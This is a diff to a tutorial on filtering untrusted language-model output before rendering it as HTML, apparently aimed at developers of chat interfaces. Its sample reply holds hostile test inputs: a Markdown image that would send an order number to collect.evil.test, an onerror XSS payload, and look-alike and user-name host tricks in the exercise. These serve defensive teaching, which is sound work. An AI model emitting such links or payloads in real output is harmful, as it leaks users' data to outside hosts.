@@ -31,52 +31,43 @@ Save this as `guard.mjs`.
 
 ```js
 const allowedHosts = new Set(['help.example.com']);
+const escape = (text) =>
+  text.replace(/[&<>"']/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' })[c]);
 
-// Model text is untrusted. Keep links to hosts we chose, drop the rest and all images.
-function cleanMarkdown(text) {
-  const removed = [];
-  const out = text.replace(/(!?)\[([^\]]*)\]\(([^)\s]+)[^)]*\)/g, (whole, bang, label, url) => {
-    let parsed;
-    try {
-      parsed = new URL(url);
-    } catch {
-      removed.push(url);
-      return label;
-    }
-    if (!bang && parsed.protocol === 'https:' && allowedHosts.has(parsed.hostname)) return `[${label}](${parsed.href})`;
-    removed.push(parsed.hostname || parsed.protocol);
-    return label;
-  });
-  return { out, removed };
+// Model text is untrusted. Build the HTML yourself: escape everything, link only chosen hosts.
+function render(text) {
+  return text
+    .split(/(https:\/\/[^\s<>"')\]]+)/)
+    .map((part, i) => {
+      const url = i % 2 === 1 ? URL.parse(part) : null;
+      if (!url || !allowedHosts.has(url.hostname)) return escape(part);
+      return `<a href="${escape(url.href)}">${escape(part)}</a>`;
+    })
+    .join('');
 }
 
 const reply = [
-  'See [our refund page](https://help.example.com/refunds).',
-  'Or [click here](https://help.example.com.evil.test/login).',
+  'Our refund page: https://help.example.com/refunds',
   '![chart](https://collect.evil.test/p?order=4411)',
-  '[run this](javascript:alert)',
+  '<img src=x onerror=alert(1)>',
 ].join('\n');
 
-const { out, removed } = cleanMarkdown(reply);
-console.log(out);
-console.log(`removed: ${removed.join(', ')}`);
+console.log(render(reply));
 ```
 
 It prints:
 
 ```text
-See [our refund page](https://help.example.com/refunds).
-Or click here.
-chart
-run this
-removed: help.example.com.evil.test, collect.evil.test, javascript:
+Our refund page: <a href="https://help.example.com/refunds">https://help.example.com/refunds</a>
+![chart](https://collect.evil.test/p?order=4411)
+&lt;img src=x onerror=alert(1)&gt;
 ```
 
-Three hostile addresses are removed and their labels kept. The exercise shows what this short filter does not see.
+Only the address on a chosen host became a link. The rest is shown as text, so the image and the script never load. The price is that no Markdown is formatted.
 
 ## Where it breaks in production
 
-- **A partial parser.** The sample handles inline Markdown links only. Reference links, raw HTML and bare addresses that the renderer turns into links get through. Parse the Markdown and filter the tree that will be rendered.
+- **Markdown brings it all back.** If you render it, images, reference links and raw HTML come with it. Use a maintained parser and filter the tree that will be rendered. Patterns that edit the source text are easy to fool.
 - **Look alike hosts.** `help.example.com.evil.test` begins with the right name. Compare the whole host.
 - **Streaming.** A check on the full answer comes too late if tokens are already on screen. Hold back what you need to inspect.
 - **Checking only the model.** Text from tools and documents reaches the screen too.
@@ -164,6 +155,6 @@ Three hostile addresses are removed and their labels kept. The exercise shows wh
 
 ## Practise
 
-**Exercise.** Add two lines to the reply in `guard.mjs`: `[reference][1]` and `[1]: https://collect.evil.test/q`. Run it and read what survives.
+**Exercise.** In `guard.mjs`, replace the host comparison with `part.startsWith('https://help.example.com')`. Add two lines to the reply, `https://help.example.com.evil.test/login` and `https://help.example.com@evil.test/`, and run it.
 
-**Expected result.** Both new lines pass through unchanged, because the pattern only matches inline links. A Markdown parser that filters the tree catches them.
+**Expected result.** Both new lines become links although neither goes to your site. The first host only begins with the right name. In the second, the right name is a user name in front of the real host.
